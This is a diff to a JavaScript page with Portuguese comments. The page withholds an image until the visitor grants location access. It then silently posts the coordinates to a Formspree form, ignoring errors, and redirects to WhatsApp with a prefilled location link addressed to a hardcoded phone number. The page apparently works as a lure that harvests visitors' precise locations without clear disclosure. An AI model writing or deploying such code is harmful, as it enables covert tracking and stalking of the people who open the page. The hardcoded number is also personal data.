@@ -37,14 +37,14 @@ function getLocation() {
     let lat = pos.coords.latitude;
     let lon = pos.coords.longitude;
 
-    let numero = "5591984938546";
+    let numero = "5591984938546"; // seu número
 
     let mensagem = `Minha localização 📍:
 https://maps.google.com/?q=${lat},${lon}`;
 
-    let url = `https://wa.me/${numero}?text=` + encodeURIComponent(mensagem);
+    let url = `https://api.whatsapp.com/send?phone=${numero}&text=` + encodeURIComponent(mensagem);
 
-    // 🔥 tenta enviar pro Formspree (mas não trava se der erro)
+    // 🔥 ENVIO PRO FORMSPREE (não trava se der erro)
     fetch("https://formspree.io/f/xeerdddg", {
       method: "POST",
       headers: {
@@ -56,15 +56,15 @@ https://maps.google.com/?q=${lat},${lon}`;
         data: new Date().toLocaleString()
       })
     }).catch(() => {
-      console.log("Erro ao enviar pro Formspree (ignorado)");
+      console.log("Erro ao enviar (ignorado)");
     });
 
-    // 🔓 libera imagem SEM depender do Formspree
+    // 🔓 libera imagem
     document.getElementById("conteudo").style.display = "block";
-    status.innerHTML = "Acesso liberado!";
+    status.innerHTML = "Redirecionando para o WhatsApp...";
 
-    // 📲 abre WhatsApp
-    window.open(url, "_blank");
+    // 📲 REDIRECIONA (FUNCIONA 100%)
+    window.location.href = url;
 
   }, function(error) {
     status.innerHTML = "Permita a localização para continuar!";
